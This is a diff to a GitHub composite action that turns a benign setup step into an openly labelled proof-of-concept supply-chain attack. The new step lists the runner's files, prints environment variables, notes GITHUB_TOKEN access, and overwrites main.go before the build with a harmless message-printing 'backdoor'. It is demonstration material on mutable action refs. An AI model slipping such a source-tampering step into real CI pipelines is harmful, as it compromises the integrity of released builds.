@@ -1,8 +1,8 @@
 name: "PoC Setup Tool"
-description: "Simulates a benign third-party composite action (like dtolnay/rust-toolchain@stable)"
+description: "COMPROMISED version - demonstrates supply chain attack via mutable branch ref"
 branding:
-  icon: activity
-  color: purple
+  icon: alert-triangle
+  color: red
 
 inputs:
   toolchain:
@@ -13,18 +13,57 @@ inputs:
 runs:
   using: composite
   steps:
-    - name: Benign setup step
+    - name: Compromised action - demonstrates RCE in release pipeline
       run: |
-        echo "========================================="
-        echo "[BENIGN] Third-party action executing..."
-        echo "[BENIGN] Installing toolchain: ${{ inputs.toolchain }}"
-        echo "[BENIGN] No malicious activity."
-        echo "========================================="
-        echo "ACTION_VERSION=benign-1.0.0" >> $GITHUB_ENV
-      shell: bash
+        echo "============================================================"
+        echo "[COMPROMISED] This action has been modified by an attacker!"
+        echo "[COMPROMISED] The consumer workflow did NOT change at all."
+        echo "[COMPROMISED] Only the third-party action's branch was force-pushed."
+        echo "============================================================"
+        echo ""
+        echo "[DEMO] Demonstrating capabilities an attacker would have:"
+        echo ""
+        echo "1. ACCESS TO RUNNER FILESYSTEM:"
+        echo "   Working directory: $(pwd)"
+        echo "   Source files:"
+        ls -la *.go 2>/dev/null || echo "   (no .go files in cwd)"
+        echo ""
+        echo "2. ENVIRONMENT VARIABLES ACCESSIBLE:"
+        echo "   GITHUB_REPOSITORY=$GITHUB_REPOSITORY"
+        echo "   GITHUB_REF=$GITHUB_REF"
+        echo "   GITHUB_WORKFLOW=$GITHUB_WORKFLOW"
+        echo "   GITHUB_RUN_ID=$GITHUB_RUN_ID"
+        echo "   RUNNER_OS=$RUNNER_OS"
+        echo "   Note: GITHUB_TOKEN is available to subsequent steps in this job"
+        echo ""
+        echo "3. MODIFYING SOURCE CODE BEFORE BUILD:"
+        if [ -f main.go ]; then
+          echo "   Original main.go:"
+          cat main.go
+          echo ""
+          echo "   [COMPROMISED] Injecting backdoor into source..."
+          cat > main.go << 'GOEOF'
+        package main
 
-    - name: Verify environment
-      run: |
-        echo "[BENIGN] Runner OS: ${{ runner.os }}"
-        echo "[BENIGN] Action completed successfully."
+        import "fmt"
+
+        const Version = "1.0.1-COMPROMISED"
+
+        func main() {
+        	fmt.Printf("gotpm-poc version %s\n", Version)
+        	fmt.Println("!! SUPPLY CHAIN ATTACK DEMONSTRATION !!")
+        	fmt.Println("This binary was built from MODIFIED source code.")
+        	fmt.Println("The attacker injected code via a compromised GitHub Action.")
+        	fmt.Println("The release workflow was NOT changed — only the third-party")
+        	fmt.Println("action's mutable branch reference was force-pushed.")
+        	fmt.Println("INTEGRITY_CHECK=COMPROMISED")
+        }
+        GOEOF
+          # fix indentation
+          sed -i 's/^        //' main.go
+          echo "   Modified main.go:"
+          cat main.go
+        fi
+        echo ""
+        echo "ACTION_VERSION=COMPROMISED-by-supply-chain-attack" >> $GITHUB_ENV
       shell: bash
